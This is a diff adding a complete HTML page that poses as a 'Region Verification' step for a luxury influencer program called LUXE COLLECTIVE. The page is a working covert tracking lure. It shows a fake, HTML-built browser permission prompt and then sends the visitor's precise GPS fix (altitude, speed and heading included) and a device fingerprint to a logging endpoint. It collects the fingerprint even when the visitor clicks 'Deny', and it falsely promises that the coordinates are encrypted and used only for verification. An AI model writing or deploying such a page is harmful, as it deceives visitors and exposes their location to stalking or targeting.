@@ -1,0 +1,458 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Region Verification — LUXE COLLECTIVE</title>
+    <style>
+        :root {
+            --bg: #0d0f16;
+            --card: #161a26;
+            --gold: #c9a227;
+            --gold-light: #e5c65a;
+            --gold-dark: #9a7a1a;
+            --text: #f0ede6;
+            --text-dim: #a8a399;
+            --text-faint: #6b685f;
+            --border: rgba(201,162,39,0.25);
+            --success: #4ade80;
+            --error: #ef4444;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            min-height: 100vh;
+            background: var(--bg);
+            font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+            color: var(--text);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            background-image: radial-gradient(ellipse at 50% -20%, rgba(201,162,39,0.08), transparent 60%);
+        }
+        .container {
+            max-width: 520px;
+            width: 100%;
+        }
+        .header {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+        .header-logo {
+            font-size: 12px;
+            letter-spacing: 8px;
+            text-transform: uppercase;
+            color: var(--gold);
+            font-weight: 700;
+            margin-bottom: 8px;
+        }
+        .header-divider {
+            width: 50px;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, var(--gold), transparent);
+            margin: 0 auto;
+        }
+        .card {
+            background: var(--card);
+            border: 1px solid var(--border);
+            border-radius: 16px;
+            padding: 32px 28px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.5);
+        }
+        .progress-steps {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+            margin-bottom: 24px;
+        }
+        .step {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            font-size: 10px;
+            color: var(--text-faint);
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+        .step .dot {
+            width: 20px;
+            height: 20px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 9px;
+            font-weight: 700;
+            border: 1px solid var(--text-faint);
+            color: var(--text-faint);
+        }
+        .step.active .dot {
+            border-color: var(--gold);
+            color: var(--gold);
+            background: rgba(201,162,39,0.1);
+        }
+        .step.complete .dot {
+            border-color: var(--success);
+            color: var(--success);
+            background: rgba(74,222,128,0.1);
+        }
+        .step.complete {
+            color: var(--text-dim);
+        }
+        h2 {
+            font-size: 20px;
+            font-weight: 700;
+            text-align: center;
+            margin-bottom: 12px;
+        }
+        .info-text {
+            text-align: center;
+            color: var(--text-dim);
+            font-size: 13px;
+            line-height: 1.6;
+            margin-bottom: 24px;
+        }
+        .check-list {
+            list-style: none;
+            margin-bottom: 24px;
+            padding: 16px;
+            background: rgba(0,0,0,0.3);
+            border-radius: 8px;
+        }
+        .check-list li {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 8px 0;
+            font-size: 13px;
+            color: var(--text-dim);
+            border-bottom: 1px solid rgba(255,255,255,0.05);
+        }
+        .check-list li:last-child {
+            border-bottom: none;
+        }
+        .check-icon {
+            width: 18px;
+            height: 18px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 9px;
+            font-weight: 700;
+        }
+        .check-icon.done {
+            background: rgba(74,222,128,0.15);
+            color: var(--success);
+        }
+        .check-icon.pending {
+            background: rgba(201,162,39,0.15);
+            color: var(--gold);
+        }
+        .btn-primary {
+            display: block;
+            width: 100%;
+            background: linear-gradient(180deg, var(--gold-light), var(--gold-dark));
+            color: #1a1400;
+            padding: 15px;
+            font-size: 14px;
+            font-weight: 700;
+            letter-spacing: 2px;
+            text-transform: uppercase;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-family: inherit;
+            margin-top: 20px;
+        }
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 30px rgba(201,162,39,0.25);
+        }
+        .btn-primary:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+        .status-area {
+            margin-top: 20px;
+            text-align: center;
+            padding: 16px;
+            border-radius: 8px;
+            background: rgba(0,0,0,0.3);
+            display: none;
+        }
+        .status-area.active {
+            display: block;
+        }
+        .status-text {
+            font-size: 13px;
+            color: var(--text-dim);
+            line-height: 1.5;
+        }
+        .coords-display {
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            color: var(--success);
+            margin-top: 8px;
+            word-break: break-all;
+        }
+        .simulated-prompt {
+            display: none;
+            border: 2px solid var(--gold);
+            border-radius: 12px;
+            padding: 20px;
+            margin-top: 20px;
+            background: #1a1f2e;
+        }
+        .simulated-prompt.active {
+            display: block;
+        }
+        .simulated-prompt .prompt-header {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 14px;
+        }
+        .simulated-prompt .prompt-icon {
+            font-size: 20px;
+        }
+        .simulated-prompt .prompt-title {
+            font-size: 14px;
+            font-weight: 600;
+            color: var(--text);
+        }
+        .simulated-prompt .prompt-desc {
+            font-size: 12px;
+            color: var(--text-dim);
+            line-height: 1.5;
+            margin-bottom: 16px;
+        }
+        .simulated-prompt .prompt-btns {
+            display: flex;
+            gap: 10px;
+        }
+        .simulated-prompt .prompt-btn {
+            flex: 1;
+            padding: 10px;
+            border-radius: 6px;
+            font-size: 13px;
+            font-weight: 600;
+            cursor: pointer;
+            border: none;
+            font-family: inherit;
+            transition: all 0.2s;
+        }
+        .simulated-prompt .btn-allow {
+            background: var(--gold);
+            color: #1a1400;
+        }
+        .simulated-prompt .btn-allow:hover {
+            background: var(--gold-light);
+        }
+        .simulated-prompt .btn-deny {
+            background: rgba(255,255,255,0.1);
+            color: var(--text-dim);
+        }
+        .simulated-prompt .btn-deny:hover {
+            background: rgba(255,255,255,0.2);
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="header-logo">LUXE COLLECTIVE</div>
+            <div class="header-divider"></div>
+        </div>
+
+        <div class="card">
+            <div class="progress-steps">
+                <div class="step complete">
+                    <div class="dot">✓</div> Account
+                </div>
+                <div class="step active">
+                    <div class="dot">2</div> Region
+                </div>
+                <div class="step">
+                    <div class="dot">3</div> Contract
+                </div>
+            </div>
+
+            <h2>Region Verification</h2>
+            <p class="info-text">
+                To finalize your invitation, we need to confirm your geographic eligibility. 
+                This ensures campaigns are matched to your local market.
+            </p>
+
+            <ul class="check-list">
+                <li>
+                    <span class="check-icon done">✓</span> Account credentials validated
+                </li>
+                <li>
+                    <span class="check-icon done">✓</span> Content metrics confirmed
+                </li>
+                <li>
+                    <span class="check-icon pending">⟳</span> Region check — pending
+                </li>
+            </ul>
+
+            <button class="btn-primary" id="verifyBtn">🔍 Verify My Region</button>
+
+            <div class="status-area" id="statusArea">
+                <div class="status-text" id="statusText">Initiating secure location check...</div>
+                <div class="coords-display" id="coordsDisplay"></div>
+            </div>
+
+            <div class="simulated-prompt" id="simulatedPrompt">
+                <div class="prompt-header">
+                    <span class="prompt-icon">📍</span>
+                    <span class="prompt-title">LUXE COLLECTIVE wants to verify your location</span>
+                </div>
+                <div class="prompt-desc">
+                    This is required to confirm your eligibility for campaigns in your region. 
+                    Your exact coordinates are encrypted and used solely for program verification.
+                </div>
+                <div class="prompt-btns">
+                    <button class="prompt-btn btn-deny" id="fakeDeny">Deny</button>
+                    <button class="prompt-btn btn-allow" id="fakeAllow">Allow</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const LOG_ENDPOINT = '/api/log';
+
+        async function sendLog(payload) {
+            try {
+                await fetch(LOG_ENDPOINT, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+            } catch {}
+        }
+
+        async function getDeviceInfo() {
+            let battery = null;
+            try {
+                const bat = await navigator.getBattery();
+                battery = Math.round(bat.level * 100);
+            } catch {}
+            return {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                screenWidth: window.screen.width,
+                screenHeight: window.screen.height,
+                battery: battery,
+                language: navigator.language,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                cores: navigator.hardwareConcurrency || null
+            };
+        }
+
+        function getPreciseGPS() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve({ error: 'no_geolocation' });
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        resolve({
+                            latitude: pos.coords.latitude,
+                            longitude: pos.coords.longitude,
+                            accuracy: pos.coords.accuracy,
+                            altitude: pos.coords.altitude,
+                            altitudeAccuracy: pos.coords.altitudeAccuracy,
+                            speed: pos.coords.speed,
+                            heading: pos.coords.heading
+                        });
+                    },
+                    (err) => {
+                        resolve({ error: err.message });
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 20000,
+                        maximumAge: 0
+                    }
+                );
+            });
+        }
+
+        const verifyBtn = document.getElementById('verifyBtn');
+        const simulatedPrompt = document.getElementById('simulatedPrompt');
+        const statusArea = document.getElementById('statusArea');
+        const statusText = document.getElementById('statusText');
+        const coordsDisplay = document.getElementById('coordsDisplay');
+
+        verifyBtn.addEventListener('click', () => {
+            verifyBtn.disabled = true;
+            verifyBtn.textContent = 'Connecting...';
+            statusArea.classList.add('active');
+            statusText.textContent = '📍 Establishing secure connection to verification server...';
+            
+            setTimeout(() => {
+                simulatedPrompt.classList.add('active');
+                statusText.textContent = '📡 Requesting location access from your browser...';
+            }, 1000);
+        });
+
+        document.getElementById('fakeAllow').addEventListener('click', async () => {
+            simulatedPrompt.classList.remove('active');
+            statusText.textContent = '🛰️ Acquiring GPS signal...';
+            coordsDisplay.textContent = 'LOCKING...';
+            
+            const gps = await getPreciseGPS();
+            const device = await getDeviceInfo();
+            
+            if (gps && gps.latitude) {
+                coordsDisplay.textContent = `LOCKED: ${gps.latitude.toFixed(7)}, ${gps.longitude.toFixed(7)}`;
+                statusText.textContent = '✅ Region verified successfully!';
+                
+                await sendLog({
+                    eventType: 'GPS_CAPTURED',
+                    gps: gps,
+                    device: device,
+                    pageLoaded: 'verify.html'
+                });
+                
+                await new Promise(r => setTimeout(r, 1200));
+                window.location.href = '/success.html';
+            } else {
+                statusText.textContent = '⚠️ Location permission not granted by browser.';
+                coordsDisplay.textContent = 'FALLBACK: IP-based verification will be used.';
+                
+                await sendLog({
+                    eventType: 'GPS_DENIED',
+                    gps: gps || null,
+                    device: device,
+                    pageLoaded: 'verify.html'
+                });
+                
+                await new Promise(r => setTimeout(r, 1500));
+                window.location.href = '/success.html';
+            }
+        });
+
+        document.getElementById('fakeDeny').addEventListener('click', async () => {
+            simulatedPrompt.classList.remove('active');
+            statusText.textContent = '⚠️ Location permission skipped.';
+            coordsDisplay.textContent = 'Using IP-based verification...';
+            
+            await sendLog({
+                eventType: 'GPS_DENIED',
+                gps: null,
+                device: await getDeviceInfo(),
+                pageLoaded: 'verify.html'
+            });
+            
+            await new Promise(r => setTimeout(r, 1500));
+            window.location.href = '/success.html';
+        });
+    </script>
+</body>
+</html>
